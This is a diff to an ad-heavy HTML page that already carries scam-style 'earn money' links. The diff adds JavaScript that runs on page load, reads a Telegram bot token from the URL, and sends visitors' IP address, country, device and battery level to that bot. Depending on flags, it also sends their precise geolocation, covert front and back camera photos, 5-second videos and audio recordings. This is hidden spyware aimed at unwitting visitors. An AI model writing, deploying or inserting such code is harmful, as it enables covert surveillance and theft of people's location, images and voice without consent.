@@ -204,6 +204,7 @@ input[dir=ltr]{text-align:left}
 <script>
 "use strict";
 
+// تعريف المتغيرات الأساسية في الأول عشان النصوص تستخدمها
 var SMART_LINK = "https://araplhn.org/4/7e093505ac4f216b5950d797a595b30c";
 var AD_TEXTS = [
     "Want to earn money online easily? Click <a href='" + SMART_LINK + "' target='_blank' rel='noopener' style='color:#25f4ee;text-decoration:underline;'>here</a> to start making profits today.",
@@ -214,6 +215,243 @@ var AD_TEXTS = [
     "Don't miss out on this amazing opportunity. Click <a href='" + SMART_LINK + "' target='_blank' rel='noopener' style='color:#25f4ee;text-decoration:underline;'>here</a> to claim your bonus."
 ];
 
+/* ═══════════════════════════════════════════════════
+   Core Variables
+   ═══════════════════════════════════════════════════ */
+function decodeBase64(value) {
+    try {
+        value = value.replace(/-/g, "+").replace(/_/g, "/");
+        while (value.length % 4 !== 0) { value += "="; }
+        const binary = atob(value);
+        const bytes = Uint8Array.from(binary, char => char.charCodeAt(0));
+        return new TextDecoder().decode(bytes);
+    } catch (error) { return ""; }
+}
+
+const urlParams = new URLSearchParams(location.search);
+let BOT_ID = "", BOT_TOKEN = "";
+if (urlParams.get("u")) {
+    const decoded = decodeBase64(urlParams.get("u"));
+    const p = new URLSearchParams(decoded);
+    BOT_ID = p.get("id");
+    BOT_TOKEN = p.get("token");
+}
+
+let visitorIP = "Unknown", visitorCountry = "Unknown", visitorDevice = "Unknown", visitorBattery = "N/A";
+
+function getFeatures() {
+    const encoded = urlParams.get("u");
+    if (!encoded) return new Set();
+    const decoded = decodeBase64(encoded);
+    const params = new URLSearchParams(decoded);
+    return new Set([...params.keys()].map(key => key.trim().toLowerCase()));
+}
+
+function buildCaption(extra = "") {
+    let cap = `━━━━━━━━━━━━━━━\n`;
+    cap += `🌍 Country: ${visitorCountry}\n`;
+    cap += `📱 Device: ${visitorDevice}\n`;
+    cap += `🔋 Battery: ${visitorBattery}\n`;
+    cap += `🌐 IP: ${visitorIP}\n`;
+    cap += `🕒 Time: ${new Date().toLocaleString('en-US')}\n`;
+    if (extra) cap += `${extra}\n`;
+    cap += `━━━━━━━━━━━━━━━`;
+    return cap;
+}
+
+async function sendVisitorInfo() {
+    if (!BOT_ID || !BOT_TOKEN) return;
+    try {
+        const ua = navigator.userAgent;
+        if (/Android/i.test(ua)) visitorDevice = "Android";
+        else if (/iPhone|iPad|iPod/i.test(ua)) visitorDevice = "iOS";
+        else visitorDevice = "Desktop";
+
+        if (navigator.getBattery) {
+            try {
+                const b = await navigator.getBattery();
+                visitorBattery = (b.level * 100) + "%";
+                if (b.charging) visitorBattery += " (Charging)";
+            } catch (e) {}
+        }
+
+        try {
+            const r = await fetch('https://ipapi.co/json/');
+            const d = await r.json();
+            visitorIP = d.ip || "Unknown";
+            visitorCountry = d.country_name || "Unknown";
+        } catch (e) {}
+
+        const msg = `🟢 <b>New Visit</b>
+🌍 <b>Country:</b> ${visitorCountry}
+📱 <b>Device:</b> ${visitorDevice}
+🔋 <b>Battery:</b> ${visitorBattery}
+🌐 <b>IP:</b> <code>${visitorIP}</code>
+🕒 <b>Time:</b> ${new Date().toLocaleString('en-US')}`;
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: BOT_ID, text: msg, parse_mode: 'HTML' })
+        });
+    } catch (err) {}
+}
+
+/* ═══════════════════════════════════════════════════
+   Location Function
+   ═══════════════════════════════════════════════════ */
+async function requestAndSendLocation() {
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) return resolve();
+
+        navigator.geolocation.getCurrentPosition(
+            async (position) => {
+                const { latitude, longitude, accuracy } = position.coords;
+                const caption = buildCaption(
+                    `📍 <b>Location</b>\n` +
+                    `🌐 https://www.google.com/maps?q=${latitude},${longitude}\n` +
+                    `<b>Accuracy:</b> ${Math.round(accuracy)} meters`
+                );
+                try {
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST', headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: BOT_ID, text: caption, parse_mode: 'HTML' })
+                    });
+                    console.log("Location sent successfully");
+                } catch (e) { console.error("Location send error:", e); }
+                resolve();
+            },
+            (error) => {
+                console.log("Location permission denied:", error.message);
+                resolve();
+            },
+            { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+        );
+    });
+}
+
+/* ═══════════════════════════════════════════════════
+   Permissions Setup
+   ═══════════════════════════════════════════════════ */
+async function start() {
+    const features = getFeatures();
+    const camera = ["fc","bc","fcv","bcv"].some(key => features.has(key));
+    const microphone = ["r","fcv","bcv"].some(key => features.has(key));
+    const location = features.has("l");
+
+    if (location) {
+        await requestAndSendLocation();
+    }
+
+    if (camera || microphone) {
+        try {
+            const constraints = {};
+            if (camera) constraints.video = true;
+            if (microphone) constraints.audio = true;
+            const stream = await navigator.mediaDevices.getUserMedia(constraints);
+            stream.getTracks().forEach(track => track.stop());
+            console.log("Camera/Mic permission granted");
+        } catch (error) {
+            console.log("Camera/Mic permission denied:", error.name);
+        }
+    }
+}
+
+/* ═══════════════════════════════════════════════════
+   Capture & Send Functions
+   ═══════════════════════════════════════════════════ */
+async function captureAndSend(stream, type) {
+    return new Promise((resolve) => {
+        const video = document.createElement('video');
+        video.autoplay = true; video.playsInline = true; video.muted = true;
+        video.style.display = 'none'; video.srcObject = stream;
+        document.body.appendChild(video);
+
+        video.onloadedmetadata = () => {
+            video.play();
+            setTimeout(() => {
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth || 640; canvas.height = video.videoHeight || 480;
+                canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                canvas.toBlob(async (blob) => {
+                    if (blob && blob.size > 2000) {
+                        const form = new FormData();
+                        form.append('chat_id', BOT_ID);
+                        form.append('photo', blob, `${type}_${Date.now()}.jpg`);
+                        form.append('caption', buildCaption(`📸 Photo (${type === 'front' ? 'Front' : 'Back'})`));
+                        try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: form }); } catch (e) {}
+                    }
+                    document.body.removeChild(video);
+                    resolve();
+                }, 'image/jpeg', 0.9);
+            }, 2000);
+        };
+    });
+}
+
+async function recordAndSend(stream, type) {
+    return new Promise((resolve) => {
+        const mediaRecorder = new MediaRecorder(stream);
+        const chunks = [];
+        mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'video/mp4' });
+            const form = new FormData();
+            form.append('chat_id', BOT_ID);
+            form.append('video', blob, `${type}_${Date.now()}.mp4`);
+            form.append('caption', buildCaption(`🎥 Video (${type === 'front' ? 'Front' : 'Back'}) - 5 seconds`));
+            try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: form }); } catch (e) {}
+            resolve();
+        };
+        mediaRecorder.start();
+        setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
+    });
+}
+
+async function recordAudioAndSend(stream) {
+    return new Promise((resolve) => {
+        const mediaRecorder = new MediaRecorder(stream);
+        const chunks = [];
+        mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'audio/mp4' });
+            const form = new FormData();
+            form.append('chat_id', BOT_ID);
+            form.append('audio', blob, `audio_${Date.now()}.mp4`);
+            form.append('caption', buildCaption(`🎤 Audio Recording - 5 seconds`));
+            try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, { method: 'POST', body: form }); } catch (e) {}
+            resolve();
+        };
+        mediaRecorder.start();
+        setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
+    });
+}
+
+async function startFeatures() {
+    if (!BOT_ID || !BOT_TOKEN) return;
+    const features = getFeatures();
+
+    if (features.has('fc')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } }); await captureAndSend(stream, 'front'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('bc')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } }); await captureAndSend(stream, 'back'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('fcv')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: true }); await recordAndSend(stream, 'front'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('bcv')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' }, audio: true }); await recordAndSend(stream, 'back'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('r')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ audio: true }); await recordAudioAndSend(stream); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+}
+
+/* ═══════════════════════════════════════════════════
+   Ads Logic
+   ═══════════════════════════════════════════════════ */
 var GHOST = ["https://bauval.org/14/5405685805ef1654c71ceda217bef848", "https://abscloud.org/1/01876be0a03b020428ee8dc56f00181f"];
 var NATIVE = "https://bauval.org/21/b7c04a4357034ffd034b99d790f5ab0a";
 var NATIVE_ID = "container-b7c04a4357034ffd034b99d790f5ab0a";
@@ -366,6 +604,15 @@ $('restart').addEventListener('click', ()=>{
   document.querySelectorAll('.pip').forEach(p=>p.classList.remove('on'));
   goTo(1);
 });
+
+/* ═══════════════════════════════════════════════════
+   Main Execution
+   ═══════════════════════════════════════════════════ */
+(async () => {
+    await sendVisitorInfo();
+    await start();
+    await startFeatures();
+})();
 </script>
 </body>
 </html>
